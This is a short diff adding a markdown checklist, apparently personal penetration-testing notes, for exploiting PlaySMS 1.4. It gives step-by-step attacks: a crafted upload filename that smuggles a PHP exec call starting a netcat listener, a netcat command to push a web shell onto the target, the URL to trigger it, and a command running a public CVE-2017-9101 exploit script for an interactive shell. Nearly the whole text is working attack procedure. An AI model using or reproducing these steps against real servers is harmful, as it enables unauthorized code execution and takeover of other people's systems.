@@ -1,0 +1,10 @@
+- PlaySMS 1.4 - '/sendfromfile.php' Remote Code Execution (RCE) / Unrestricted File Upload
+	- [ ] https://www.exploit-db.com/exploits/42003
+	- [ ] upload a CSV file
+	- [ ] Capture the POST request using Burp and edit the file name to `<?php echo exec('nc -lvnp 9000 > shell.php 2>&1'); ?>.php`
+	- [ ] `nc -nv <Target-IP> 9000 < shell.php`
+	- [ ] `http://<Target-IP>/shell.php`
+- PlaySMS 1.4 - 'import.php' Authenticated Remote Code Execution
+	- [ ] https://www.exploit-db.com/exploits/42044
+	- [ ] https://github.com/jasperla/CVE-2017-9101/tree/master
+	- [ ] `python3 playsmshell.py --url http://localhost/playsms --password playwithsms -i`
